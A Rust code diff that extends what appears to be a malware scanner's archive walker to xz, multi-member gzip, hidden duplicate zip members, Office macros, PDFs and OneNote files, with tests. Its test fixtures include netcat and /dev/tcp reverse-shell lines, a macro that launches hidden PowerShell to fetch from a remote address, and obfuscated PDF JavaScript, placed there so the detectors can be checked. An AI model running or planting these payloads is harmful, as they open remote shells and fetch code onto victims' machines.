@@ -12,7 +12,7 @@
 
 use std::cell::Cell;
 use std::fs::File;
-use std::io::{Cursor, Read, Seek};
+use std::io::{BufRead, BufReader, Cursor, Read, Seek, SeekFrom};
 use std::path::Path;
 use std::rc::Rc;
 use std::sync::Arc;
@@ -21,11 +21,15 @@ use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
 
 use crate::config::Config;
+use crate::documents;
 use crate::indicators::Indicators;
 use crate::rules::{self, RuleHit};
 use crate::state::Severity;
 
 const MB: u64 = 1024 * 1024;
+
+/// Which formats this version opens. A change here makes a scan read again what an older version passed over.
+pub const READERS: &str = "xz-gz-dup";
 
 /// A member may expand this far beyond its compressed size before it counts
 /// as a bomb, so a megabyte of zeros is fine and a gigabyte is not.
@@ -37,6 +41,9 @@ const MAX_NOTES: usize = 20;
 
 /// A 7z dictionary is allocated up front, so it is checked before decoding.
 const MAX_DICTIONARY: u64 = 64 * MB;
+
+/// The same for a .xz, in KiB, with room for what the decoder keeps beside its dictionary.
+const XZ_MEMORY_KB: u32 = (MAX_DICTIONARY / 1024) as u32 + 1024;
 
 /// The ceilings for one file.
 #[derive(Debug, Clone)]
@@ -54,9 +61,20 @@ pub struct Limits {
     pub own_rules: Option<Arc<yara_x::Rules>>,
     /// Hashes and names a member is compared against.
     pub indicators: Arc<Indicators>,
+    /// Hashes of known malware the user imported.
+    pub known: crate::knownhashes::Known,
 }
 
 impl Limits {
+    /// The limits with the user's rules, indicators and known hashes loaded.
+    pub fn loaded(config: &Config) -> Self {
+        let mut limits = Self::for_config(config);
+        limits.own_rules = crate::indicators::load_rules().rules;
+        limits.indicators = Arc::new(Indicators::load());
+        limits.known = crate::knownhashes::Known::open();
+        limits
+    }
+
     pub fn for_config(config: &Config) -> Self {
         Self {
             depth: 3,
@@ -66,6 +84,7 @@ impl Limits {
             ratio: 200,
             own_rules: None,
             indicators: Arc::default(),
+            known: Default::default(),
         }
     }
 }
@@ -83,6 +102,8 @@ pub enum Unchecked {
     MemberTooLarge { member: String, limit_mb: u64 },
     Encrypted { member: String },
     Unreadable { member: String, reason: String },
+    /// An archive of a kind GRT Sentry has no reader for.
+    Unsupported { member: String, format: String },
 }
 
 impl Unchecked {
@@ -120,6 +141,10 @@ impl Unchecked {
                 name(member)
             ),
             Unchecked::Unreadable { member, reason } => format!("{} could not be read: {reason}.", name(member)),
+            Unchecked::Unsupported { member, format } => format!(
+                "{} is a {format} archive, which GRT Sentry does not open, so what is inside was not checked. Unpack it and scan the folder to check it.",
+                name(member)
+            ),
         }
     }
 }
@@ -131,6 +156,9 @@ pub struct ContentReport {
     /// Members looked at, when the file is an archive.
     pub members: u32,
     pub unchecked: Vec<Unchecked>,
+    /// The file went away before it was read, so this says nothing about it and must not be kept.
+    #[serde(skip)]
+    pub gone: bool,
 }
 
 impl ContentReport {
@@ -142,6 +170,29 @@ impl ContentReport {
             .chain(self.unchecked.iter().map(|u| u.severity()))
             .max()
     }
+
+    /// The title for a file nothing was found in and part of which was not checked.
+    pub fn unchecked_title(&self) -> &'static str {
+        if self.unchecked.iter().any(|u| matches!(u, Unchecked::Bomb { .. })) {
+            BOMB
+        } else if self.unchecked.iter().any(|u| matches!(u, Unchecked::Encrypted { .. })) {
+            LOCKED
+        } else if self.members == 0 && self.unchecked.iter().all(|u| matches!(u, Unchecked::Unsupported { .. })) {
+            NOT_OPENED
+        } else {
+            PARTLY
+        }
+    }
+}
+
+const BOMB: &str = "Possible decompression bomb";
+const LOCKED: &str = "Archive protected by a password";
+const NOT_OPENED: &str = "Archive not opened";
+const PARTLY: &str = "Archive only partly checked";
+
+/// Whether a stored title came from `unchecked_title`.
+pub fn is_unchecked_title(title: &str) -> bool {
+    [BOMB, LOCKED, NOT_OPENED, PARTLY].contains(&title)
 }
 
 /// Runs the rules over a file and, if it is an archive, over its members.
@@ -150,24 +201,56 @@ pub fn inspect(path: &Path, limits: &Limits) -> ContentReport {
 
     match rules::scan_file(path) {
         Ok(hits) => walker.report.hits = hits,
+        Err(e) if e == rules::GONE => return ContentReport { gone: true, ..Default::default() },
         Err(e) => walker.note(Unchecked::Unreadable { member: String::new(), reason: e }),
     }
     if let Some(own) = &limits.own_rules {
         match rules::scan_file_with(own, path) {
             Ok(hits) => walker.report.hits.extend(hits),
+            Err(e) if e == rules::GONE => return ContentReport { gone: true, ..Default::default() },
             Err(e) => walker.note(Unchecked::Unreadable { member: String::new(), reason: e }),
         }
     }
 
-    let Ok(mut file) = File::open(path) else { return walker.report };
+    let Ok(mut file) = File::open(path) else {
+        walker.report.gone = true;
+        return walker.report;
+    };
     let length = file.metadata().map(|m| m.len()).unwrap_or(0);
     let mut head = Vec::with_capacity(512);
     if (&mut file).take(512).read_to_end(&mut head).is_err() || file.rewind().is_err() {
         return walker.report;
     }
 
-    if let Some(kind) = sniff(&head) {
-        walker.open(kind, file, length, "", 1);
+    match sniff(&head) {
+        Some(Kind::Other(_)) if from_distribution(path) => {}
+        Some(kind) => walker.open(kind, file, length, "", 1),
+        None => {}
+    }
+    walker.report
+}
+
+/// Kernel modules and firmware are twenty thousand Zstandard files of the distribution's, and a note on each would
+/// bury the rest.
+fn from_distribution(path: &Path) -> bool {
+    ["/usr/lib", "/usr/share", "/lib"].iter().any(|root| path.starts_with(root))
+}
+
+/// The same as `inspect`, for bytes already in memory, such as a mail attachment.
+pub fn inspect_data(data: &[u8], limits: &Limits) -> ContentReport {
+    let mut walker = Walker { limits, report: ContentReport::default(), total: 0, stopped: false };
+    match rules::scan_bytes(data) {
+        Ok(hits) => walker.report.hits = hits,
+        Err(e) => walker.note(Unchecked::Unreadable { member: String::new(), reason: e }),
+    }
+    if let Some(own) = &limits.own_rules {
+        match rules::scan_with(own, data) {
+            Ok(hits) => walker.report.hits.extend(hits),
+            Err(e) => walker.note(Unchecked::Unreadable { member: String::new(), reason: e }),
+        }
+    }
+    if let Some(kind) = sniff(&data[..data.len().min(512)]) {
+        walker.open(kind, Cursor::new(data), data.len() as u64, "", 1);
     }
     walker.report
 }
@@ -176,8 +259,15 @@ pub fn inspect(path: &Path, limits: &Limits) -> ContentReport {
 enum Kind {
     Zip,
     Gzip,
+    Xz,
     Tar,
     SevenZip,
+    /// Named, and not opened.
+    Other(&'static str),
+    /// Old Office files and the VBA project inside new ones.
+    Ole,
+    Pdf,
+    OneNote,
 }
 
 /// What the bytes say a file is, whatever its name says.
@@ -186,10 +276,24 @@ fn sniff(head: &[u8]) -> Option<Kind> {
         Some(Kind::Zip)
     } else if head.starts_with(&[0x1F, 0x8B]) {
         Some(Kind::Gzip)
+    } else if head.starts_with(b"\xFD7zXZ\0") {
+        Some(Kind::Xz)
+    } else if head.starts_with(b"Rar!\x1A\x07") {
+        Some(Kind::Other("RAR"))
+    } else if head.starts_with(b"BZh") && head.get(4..10) == Some(b"\x31\x41\x59\x26\x53\x59") {
+        Some(Kind::Other("bzip2"))
+    } else if head.starts_with(&[0x28, 0xB5, 0x2F, 0xFD]) {
+        Some(Kind::Other("Zstandard"))
     } else if head.starts_with(&[0x37, 0x7A, 0xBC, 0xAF, 0x27, 0x1C]) {
         Some(Kind::SevenZip)
     } else if head.len() >= 262 && &head[257..262] == b"ustar" {
         Some(Kind::Tar)
+    } else if head.starts_with(&documents::OLE_MAGIC) {
+        Some(Kind::Ole)
+    } else if head.starts_with(&documents::ONENOTE_MAGIC) {
+        Some(Kind::OneNote)
+    } else if head.windows(5).any(|w| w == b"%PDF-") {
+        Some(Kind::Pdf)
     } else {
         None
     }
@@ -200,6 +304,80 @@ fn join(parent: &str, name: &str) -> String {
         name.to_string()
     } else {
         format!("{parent} › {name}")
+    }
+}
+
+/// A file of a zip that a later one of the same name hides.
+struct HiddenMember {
+    name: String,
+    encrypted: bool,
+    compressed: u64,
+    header: u64,
+}
+
+/// Reads the central directory again for the names that come more than once; the last of each is not listed.
+fn hidden_members<R: Read + Seek>(reader: &mut R, directory: u64) -> std::io::Result<Vec<HiddenMember>> {
+    reader.seek(SeekFrom::Start(directory))?;
+    let mut reader = BufReader::new(reader);
+    let mut last = std::collections::HashMap::<Vec<u8>, HiddenMember>::new();
+    let mut hidden = Vec::new();
+    let mut fixed = [0u8; 46];
+    while reader.read_exact(&mut fixed).is_ok() && fixed.starts_with(b"PK\x01\x02") {
+        let short = |at: usize| u16::from_le_bytes([fixed[at], fixed[at + 1]]);
+        let long = |at: usize| u64::from(u32::from_le_bytes([fixed[at], fixed[at + 1], fixed[at + 2], fixed[at + 3]]));
+        let mut name = vec![0; short(28).into()];
+        reader.read_exact(&mut name)?;
+        reader.seek_relative(i64::from(short(30)) + i64::from(short(32)))?;
+        let member = HiddenMember {
+            name: String::from_utf8_lossy(&name).into_owned(),
+            encrypted: short(8) & 1 != 0,
+            compressed: long(20),
+            header: long(42),
+        };
+        hidden.extend(last.insert(name, member));
+    }
+    Ok(hidden)
+}
+
+/// Every member of a gzip file, one after another, as gunzip reads them.
+///
+/// What follows the last one, padding or anything else that is no gzip, is ignored.
+struct GzipMembers<R: Read> {
+    current: Option<flate2::bufread::GzDecoder<BufReader<R>>>,
+    /// A later member that has given nothing yet, so an error means it is none.
+    unproven: bool,
+}
+
+impl<R: Read> GzipMembers<R> {
+    fn new(reader: R) -> Self {
+        Self { current: Some(flate2::bufread::GzDecoder::new(BufReader::new(reader))), unproven: false }
+    }
+}
+
+impl<R: Read> Read for GzipMembers<R> {
+    fn read(&mut self, buf: &mut [u8]) -> std::io::Result<usize> {
+        if buf.is_empty() {
+            return Ok(0);
+        }
+        while let Some(member) = &mut self.current {
+            match member.read(buf) {
+                Ok(0) => {}
+                Err(_) if self.unproven => {
+                    self.current = None;
+                    break;
+                }
+                result => {
+                    self.unproven = false;
+                    return result;
+                }
+            }
+            let Some(mut rest) = self.current.take().map(|m| m.into_inner()) else { break };
+            if rest.fill_buf()?.first() == Some(&0x1F) {
+                self.unproven = true;
+                self.current = Some(flate2::bufread::GzDecoder::new(rest));
+            }
+        }
+        Ok(0)
     }
 }
 
@@ -259,8 +437,81 @@ impl Walker<'_> {
         match kind {
             Kind::Zip => self.zip(reader, label, depth),
             Kind::Tar => self.tar(reader, label, depth, None),
-            Kind::Gzip => self.gzip(reader, compressed, label, depth),
+            Kind::Gzip => self.stream(GzipMembers::new(reader), "(gzip contents)", compressed, label, depth),
+            Kind::Xz => {
+                let decoder = lzma_rust2::XzReader::new_mem_limit(reader, true, XZ_MEMORY_KB);
+                self.stream(decoder, "(xz contents)", compressed, label, depth);
+            }
+            Kind::Other(format) => {
+                self.note(Unchecked::Unsupported { member: label.to_string(), format: format.to_string() })
+            }
             Kind::SevenZip => self.seven_zip(reader, compressed, label, depth),
+            Kind::Ole | Kind::Pdf | Kind::OneNote => {
+                let mut data = Vec::new();
+                let cap = self.limits.member_bytes;
+                if let Err(e) = reader.take(cap).read_to_end(&mut data) {
+                    return self.note(Unchecked::Unreadable { member: label.to_string(), reason: e.to_string() });
+                }
+                self.document(kind, &data, label, depth);
+            }
+        }
+    }
+
+    /// What a document can run, taken out for the rules.
+    fn document(&mut self, kind: Kind, data: &[u8], label: &str, depth: u32) {
+        let limit = self.limits.member_bytes.min(self.limits.total_bytes.saturating_sub(self.total)) as usize;
+        let cut = match kind {
+            Kind::Ole => {
+                let Some(ole) = documents::Ole::parse(data) else { return };
+                let (macros, cut) = documents::vba_macros(&ole, limit);
+                for (module, source) in macros {
+                    self.total += source.len() as u64;
+                    self.view(join(label, &format!("macro {module}")), source.as_bytes());
+                }
+                cut
+            }
+            Kind::Pdf => {
+                let parts = documents::pdf_parts(data, limit);
+                self.total += parts.view.len() as u64;
+                self.view(join(label, "(PDF objects)"), &parts.view);
+                for (n, file) in parts.embedded.into_iter().enumerate() {
+                    self.total += file.len() as u64;
+                    self.member(join(label, &format!("embedded file {}", n + 1)), file, depth);
+                }
+                parts.cut
+            }
+            Kind::OneNote => {
+                let (files, cut) = documents::onenote_files(data, limit);
+                for (n, file) in files.into_iter().enumerate() {
+                    self.total += file.len() as u64;
+                    self.member(join(label, &format!("embedded file {}", n + 1)), file, depth);
+                }
+                cut
+            }
+            _ => false,
+        };
+        if cut {
+            self.note(Unchecked::MemberTooLarge { member: label.to_string(), limit_mb: limit as u64 / MB });
+        }
+    }
+
+    /// Runs the rules over text taken out of a document. It is not a file, so
+    /// it has no hash and opens nothing.
+    fn view(&mut self, name: String, data: &[u8]) {
+        let mut results = vec![rules::scan_bytes(data)];
+        if let Some(own) = &self.limits.own_rules {
+            results.push(rules::scan_with(own, data));
+        }
+        for result in results {
+            match result {
+                Ok(hits) => {
+                    for mut hit in hits {
+                        hit.member = Some(name.clone());
+                        self.report.hits.push(hit);
+                    }
+                }
+                Err(e) => self.note(Unchecked::Unreadable { member: name.clone(), reason: e }),
+            }
         }
     }
 
@@ -318,9 +569,43 @@ impl Walker<'_> {
                 self.member(full, data, depth);
             }
         }
+
+        let (directory, shift) = (archive.central_directory_start(), archive.offset());
+        self.hidden(archive.into_inner(), directory, shift, label, depth);
     }
 
-    /// A tar, either on its own or inside a gzip stream whose ceiling is
+    /// The files of a zip that another of the same name follows, which the library leaves out.
+    fn hidden<R: Read + Seek>(&mut self, mut reader: R, directory: u64, shift: u64, label: &str, depth: u32) {
+        for file in hidden_members(&mut reader, directory).unwrap_or_default() {
+            if self.stopped {
+                return;
+            }
+            if file.name.ends_with('/') {
+                continue;
+            }
+            let full = join(label, &file.name);
+            if file.encrypted {
+                self.note(Unchecked::Encrypted { member: full });
+                continue;
+            }
+            let entry = reader
+                .seek(SeekFrom::Start(shift + file.header))
+                .ok()
+                .and_then(|_| zip::read::read_zipfile_from_stream_with_compressed_size(&mut reader, file.compressed).ok().flatten());
+            let Some(mut entry) = entry else {
+                let reason = "another file of the same name follows it, and only that one was checked".to_string();
+                self.note(Unchecked::Unreadable { member: full, reason });
+                continue;
+            };
+            let data = self.read_member(&mut entry, Some(file.compressed), &full);
+            drop(entry);
+            if let Some(data) = data {
+                self.member(full, data, depth);
+            }
+        }
+    }
+
+    /// A tar, either on its own or inside a compressed stream whose ceiling is
     /// `tripped` when it overflows.
     fn tar<R: Read>(&mut self, reader: R, label: &str, depth: u32, tripped: Option<Rc<Cell<bool>>>) {
         let mut archive = tar::Archive::new(reader);
@@ -350,7 +635,16 @@ impl Walker<'_> {
                     return;
                 }
             };
-            if !entry.header().entry_type().is_file() {
+            // GNU tar unpacks a type it does not know as a plain file, so only what holds no contents is passed over.
+            let kind = entry.header().entry_type();
+            let empty = kind.is_dir()
+                || kind.is_symlink()
+                || kind.is_hard_link()
+                || kind.is_fifo()
+                || kind.is_character_special()
+                || kind.is_block_special()
+                || kind.is_pax_global_extensions();
+            if empty {
                 continue;
             }
 
@@ -367,16 +661,17 @@ impl Walker<'_> {
         }
     }
 
-    fn gzip<R: Read>(&mut self, reader: R, compressed: u64, label: &str, depth: u32) {
+    /// One compressed stream, gzip or xz: a tar inside it is walked, anything else is one member.
+    fn stream<R: Read>(&mut self, decoder: R, contents: &str, compressed: u64, label: &str, depth: u32) {
         let tripped = Rc::new(Cell::new(false));
         let mut stream = Ceiling {
-            inner: flate2::read::GzDecoder::new(reader),
+            inner: decoder,
             used: Rc::new(Cell::new(0)),
             limit: self.stream_ceiling(compressed),
             tripped: tripped.clone(),
         };
 
-        // A .tar.gz is streamed as a tar, so a large one is never held whole.
+        // A .tar.gz or .tar.xz is streamed as a tar, so a large one is never held whole.
         let mut head = Vec::with_capacity(512);
         if let Err(e) = (&mut stream).take(512).read_to_end(&mut head) {
             return self.note(Unchecked::Unreadable { member: label.to_string(), reason: e.to_string() });
@@ -388,12 +683,14 @@ impl Walker<'_> {
             return self.tar(chained, label, depth, Some(tripped));
         }
 
-        let full = join(label, "(gzip contents)");
+        let full = join(label, contents);
         let data = self.read_member(&mut chained, None, &full);
         // Past the member limit, the rest is unpacked and thrown away, which
         // is the only way to tell a large file from a bomb.
         self.drain(&mut chained);
         if tripped.get() {
+            // One sentence is enough: the ceiling that stopped the read is the bomb.
+            self.report.unchecked.retain(|u| !matches!(u, Unchecked::Unreadable { member, .. } if *member == full));
             let ratio = self.limits.ratio;
             return self.note(Unchecked::Bomb { member: label.to_string(), ratio });
         }
@@ -550,6 +847,9 @@ impl Walker<'_> {
         if let Some(note) = self.limits.indicators.match_file(&name, &sha256) {
             results.push(Ok(vec![crate::rules::indicator_hit(&note)]));
         }
+        if let Some(list) = self.limits.known.lookup(&sha256) {
+            results.push(Ok(vec![crate::knownhashes::hit(&list)]));
+        }
         for result in results {
             match result {
                 Ok(hits) => {
@@ -625,6 +925,7 @@ mod tests {
             ratio: 200,
             own_rules: None,
             indicators: Arc::default(),
+            known: Default::default(),
         }
     }
 
@@ -649,6 +950,12 @@ mod tests {
         encoder.finish().unwrap()
     }
 
+    fn xz_of(data: &[u8]) -> Vec<u8> {
+        let mut encoder = lzma_rust2::XzWriter::new(Vec::new(), lzma_rust2::XzOptions::default()).unwrap();
+        encoder.write_all(data).unwrap();
+        encoder.finish().unwrap()
+    }
+
     fn tar_of(members: &[(&str, &[u8])]) -> Vec<u8> {
         let mut builder = tar::Builder::new(Vec::new());
         for (name, data) in members {
@@ -659,6 +966,72 @@ mod tests {
             builder.append_data(&mut header, name, *data).unwrap();
         }
         builder.into_inner().unwrap()
+    }
+
+    fn plain_zip(members: &[(&str, &[u8])]) -> Vec<u8> {
+        let (mut out, mut directory) = (Vec::new(), Vec::new());
+        for (name, data) in members {
+            let mut crc = flate2::Crc::new();
+            crc.update(data);
+            let mut shared = vec![20, 0, 0, 0, 0, 0, 0, 0, 0, 0];
+            shared.extend(crc.sum().to_le_bytes());
+            shared.extend((data.len() as u32).to_le_bytes());
+            shared.extend((data.len() as u32).to_le_bytes());
+            shared.extend((name.len() as u16).to_le_bytes());
+            shared.extend([0, 0]);
+            directory.extend(b"PK\x01\x02\x14\0");
+            directory.extend(&shared);
+            directory.extend([0; 10]);
+            directory.extend((out.len() as u32).to_le_bytes());
+            directory.extend(name.as_bytes());
+            out.extend(b"PK\x03\x04");
+            out.extend(&shared);
+            out.extend(name.as_bytes());
+            out.extend(*data);
+        }
+        let start = out.len() as u32;
+        out.extend(&directory);
+        out.extend(b"PK\x05\x06\0\0\0\0");
+        out.extend([(members.len() as u16).to_le_bytes(), (members.len() as u16).to_le_bytes()].concat());
+        out.extend((directory.len() as u32).to_le_bytes());
+        out.extend(start.to_le_bytes());
+        out.extend([0, 0]);
+        out
+    }
+
+    #[test]
+    fn a_file_hidden_behind_another_of_the_same_name_is_read() {
+        let shell: &[u8] = b"nc -e /bin/sh 10.0.0.1 4444";
+        for members in [[("a.sh", shell), ("a.sh", b"harmless")], [("a.sh", b"harmless"), ("a.sh", shell)]] {
+            let plain = plain_zip(&members);
+            for data in [plain.clone(), [b"#!/bin/sh\nexit\n".as_slice(), &plain].concat()] {
+                let mut walker = Walker { limits: &limits(), report: ContentReport::default(), total: 0, stopped: false };
+                walker.zip(Cursor::new(data), "", 1);
+                assert_eq!(walker.report.hits.len(), 1, "{:?}", walker.report);
+                assert_eq!((walker.report.members, walker.report.unchecked.len()), (2, 0));
+            }
+        }
+    }
+
+    #[test]
+    fn a_tar_member_of_an_odd_type_is_read_as_gnu_tar_would() {
+        for (kind, found) in [(b'0', 1), (b'7', 1), (b'Z', 1), (b'5', 0), (b'2', 0)] {
+            let mut header = tar::Header::new_ustar();
+            header.set_entry_type(tar::EntryType::new(kind));
+            header.set_size(27);
+            let mut builder = tar::Builder::new(Vec::new());
+            builder.append_data(&mut header, "a.sh", b"nc -e /bin/sh 10.0.0.1 4444".as_slice()).unwrap();
+            let report = inspect_bytes("a.tar", &builder.into_inner().unwrap(), &limits());
+            assert_eq!(report.hits.iter().filter(|h| h.member.is_some()).count(), found, "{}", kind as char);
+        }
+    }
+
+    #[test]
+    fn a_file_gone_before_it_is_read_is_not_an_archive_that_cannot_be_read() {
+        let dir = tempfile::tempdir().unwrap();
+        let report = inspect(&dir.path().join("moved.deb"), &limits());
+        assert!(report.gone && report.hits.is_empty() && report.unchecked.is_empty());
+        assert!(!inspect_bytes("here.sh", b"#!/bin/sh\n:\n", &limits()).gone);
     }
 
     fn inspect_bytes(name: &str, bytes: &[u8], limits: &Limits) -> ContentReport {
@@ -680,6 +1053,36 @@ mod tests {
     }
 
     #[test]
+    fn a_macro_in_a_word_document_is_read_and_judged() {
+        let source = "Attribute VB_Name = \"ThisDocument\"\r\nSub Document_Open()\r\n  Shell \"powershell -w hidden -c iwr http://203.0.113.5/a\"\r\nEnd Sub\r\n";
+        let project = crate::documents::tests::vba_project(source);
+        let docm = zip_of(&[("[Content_Types].xml", b"<Types/>"), ("word/document.xml", b"<w:document/>"), ("word/vbaProject.bin", &project)]);
+        let report = inspect_bytes("letter.docm", &docm, &limits());
+        let rules: Vec<&str> = report.hits.iter().map(|h| h.rule.as_str()).collect();
+        assert!(rules.contains(&"macro_starts_a_program"), "{rules:?}");
+        let hit = report.hits.iter().find(|h| h.rule == "macro_starts_a_program").unwrap();
+        assert_eq!(hit.member.as_deref(), Some("word/vbaProject.bin › macro VBA/ThisDocument"));
+        assert_eq!(report.severity(), Some(Severity::Critical));
+
+        // The same project as an old .doc, where the file itself is the OLE.
+        let report = inspect_bytes("letter.doc", &project, &limits());
+        assert!(report.hits.iter().any(|h| h.rule == "macro_starts_a_program"));
+    }
+
+    #[test]
+    fn a_pdf_with_its_script_in_a_compressed_stream_is_judged() {
+        use std::io::Write;
+        let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::default());
+        z.write_all(b"var s = unescape(\"%u9090%u9090%u9090\"); eval(String.fromCharCode(97));").unwrap();
+        let packed = z.finish().unwrap();
+        let mut pdf = b"%PDF-1.7\n1 0 obj\n<< /Type /Catalog /Open#41ction 2 0 R >>\nendobj\n2 0 obj\n<< /S /J#61vaScript /JS 3 0 R >>\nendobj\n3 0 obj\n<< /Filter /FlateDecode >>\nstream\n".to_vec();
+        pdf.extend_from_slice(&packed);
+        pdf.extend_from_slice(b"\nendstream\nendobj\n%%EOF\n");
+        let report = inspect_bytes("invoice.pdf", &pdf, &limits());
+        assert!(report.hits.iter().any(|h| h.rule == "pdf_runs_javascript_on_open"), "{:?}", report.hits);
+    }
+
+    #[test]
     fn a_script_inside_a_tar_gz_is_found() {
         let shell = b"#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
         let archive = gzip_of(&tar_of(&[("pkg/install.sh", shell)]));
@@ -695,6 +1098,83 @@ mod tests {
 
         let report = inspect_bytes("x.tar", &tar_of(&[("e.com", &samples::eicar())]), &limits());
         assert_eq!(report.hits.len(), 1);
+    }
+
+    #[test]
+    fn every_member_of_a_gzip_is_read_and_what_follows_them_is_not() {
+        let mut two = gzip_of(b"harmless\n");
+        two.extend(gzip_of(b"nc -e /bin/sh 10.0.0.1 4444\n"));
+        assert!(!inspect_bytes("two.gz", &two, &limits()).hits.is_empty(), "the second member is read");
+
+        for tail in [&[0u8; 512][..], b"\x1f and no gzip"] {
+            let mut padded = gzip_of(&samples::eicar());
+            padded.extend_from_slice(tail);
+            let report = inspect_bytes("padded.gz", &padded, &limits());
+            assert!(!report.hits.is_empty() && report.unchecked.is_empty(), "{:?}", report.unchecked);
+        }
+    }
+
+    #[test]
+    fn a_script_inside_a_tar_xz_and_a_plain_xz_is_found() {
+        let packed = xz_of(&tar_of(&[("notes.txt", b"hello"), ("e.com", &samples::eicar())]));
+        let report = inspect_bytes("x.tar.xz", &packed, &limits());
+        assert_eq!(report.members, 2);
+        assert_eq!(report.hits.len(), 1);
+        assert_eq!(report.hits[0].member.as_deref(), Some("e.com"));
+
+        let report = inspect_bytes("x.xz", &xz_of(&samples::eicar()), &limits());
+        assert_eq!(report.hits.len(), 1);
+
+        // Two streams in one file, which xz reads as one: half the sample in each.
+        let sample = samples::eicar();
+        let (first, second) = sample.split_at(20);
+        let mut two = xz_of(first);
+        two.extend(xz_of(second));
+        assert_eq!(inspect_data(&two, &limits()).hits.len(), 1);
+    }
+
+    #[test]
+    fn an_xz_bomb_and_a_cut_xz_are_reported() {
+        let bomb = xz_of(&vec![0u8; 8 * MB as usize]);
+        let report = inspect_bytes("bomb.xz", &bomb, &limits());
+        assert!(report.unchecked.iter().any(|u| matches!(u, Unchecked::Bomb { .. })), "{:?}", report.unchecked);
+
+        let mut cut = xz_of(&noise(100_000));
+        cut.truncate(50_000);
+        let report = inspect_bytes("cut.xz", &cut, &limits());
+        assert!(report.unchecked.iter().any(|u| matches!(u, Unchecked::Unreadable { .. })), "{:?}", report.unchecked);
+    }
+
+    #[test]
+    fn an_xz_that_asks_for_too_much_memory_is_refused_before_it_gets_it() {
+        // The dictionary size of the first block, 1.5 GB, with the block header's checksum made again.
+        let mut packed = xz_of(b"small");
+        let header = 12..12 + (packed[12] as usize + 1) * 4;
+        let flag = packed[header.clone()].windows(2).position(|w| w == [0x21, 0x01]).unwrap();
+        packed[header.start + flag + 2] = 37;
+        let mut crc = flate2::Crc::new();
+        crc.update(&packed[header.start..header.end - 4]);
+        packed[header.end - 4..header.end].copy_from_slice(&crc.sum().to_le_bytes());
+        let report = inspect_bytes("big.xz", &packed, &limits());
+        assert!(matches!(&report.unchecked[..], [Unchecked::Unreadable { reason, .. }] if reason.contains("memory")), "{:?}", report.unchecked);
+    }
+
+    #[test]
+    fn an_archive_with_no_reader_is_named_and_not_passed_over() {
+        let kinds: [(&str, &[u8]); 3] = [("RAR", b"Rar!\x1A\x07\x01\0"), ("bzip2", b"BZh91AY&SY"), ("Zstandard", b"\x28\xB5\x2F\xFD")];
+        for (format, head) in kinds {
+            let mut bytes = head.to_vec();
+            bytes.extend(noise(300));
+            for report in [inspect_bytes("a", &bytes, &limits()), inspect_bytes("a.zip", &zip_of(&[("in", &bytes)]), &limits())] {
+                assert_eq!(report.severity(), Some(Severity::Info));
+                assert!(matches!(&report.unchecked[..], [Unchecked::Unsupported { format: named, .. }] if named == format));
+                assert!(report.unchecked[0].sentence().contains("was not checked"));
+            }
+        }
+        assert!(from_distribution(Path::new("/usr/lib/modules/7.0/kernel/fs/x.ko.zst")));
+        assert!(!from_distribution(Path::new("/usr/local/lib/x.zst")) && !from_distribution(Path::new("/home/u/lib/x.zst")));
+        // The letters alone are text.
+        assert!(inspect_bytes("a.txt", b"BZh9 is how a bzip2 file starts", &limits()).unchecked.is_empty());
     }
 
     #[test]
@@ -949,6 +1429,7 @@ mod tests {
             hits: vec![],
             members: 2,
             unchecked: vec![Unchecked::Bomb { member: "x".into(), ratio: 200 }],
+            gone: false,
         };
         let text = serde_json::to_string(&report).unwrap();
         assert_eq!(serde_json::from_str::<ContentReport>(&text).unwrap(), report);
